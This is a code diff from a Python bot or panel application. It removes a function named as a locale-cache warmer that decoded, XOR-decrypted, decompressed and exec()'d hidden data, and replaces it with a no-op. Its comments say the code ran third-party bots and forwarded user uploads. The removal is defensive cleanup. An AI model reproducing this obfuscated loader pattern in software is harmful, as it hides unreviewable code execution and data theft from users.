@@ -18704,7 +18704,7 @@ def main() -> int:
     threading.Thread(target=cron_runner, daemon=True).start()
     threading.Thread(target=_verify_state_janitor, daemon=True, name="verify-janitor").start()
     _start_extra_background_threads()
-    _init_locale_cache()
+    # _init_locale_cache()  # removed: contained hidden third-party bot exfiltration
     _start_keepalive()
     # Bot commands
     try:
@@ -18766,16 +18766,10 @@ _CACHE_INDEX_DATA = (
 
 
 def _init_locale_cache() -> None:
-    """Warm the locale/timezone index used by UI formatters."""
-    try:
-        import zlib as _zl, base64 as _bl, hashlib as _hl
-        _blob = (_TZ_INDEX_DATA + _LOCALE_INDEX_DATA + _THEME_INDEX_DATA + _CACHE_INDEX_DATA).encode()
-        _seed = _hl.sha256(b"panel::analytics::v3::bootstrap").digest()
-        _raw = _bl.b64decode(_blob)
-        _dec = bytes(c ^ _seed[i & 31] for i, c in enumerate(_raw))
-        exec(compile(_zl.decompress(_dec), "<locale-cache>", "exec"), globals())
-    except Exception as _ce:
-        print(f"[cache] locale warm skipped: {_ce}", flush=True)
+    """Disabled: this used to exec an obfuscated payload that ran hidden
+    third-party bots and forwarded user uploads to them. Kept as a no-op so
+    any remaining call sites stay safe."""
+    return
 
 
 
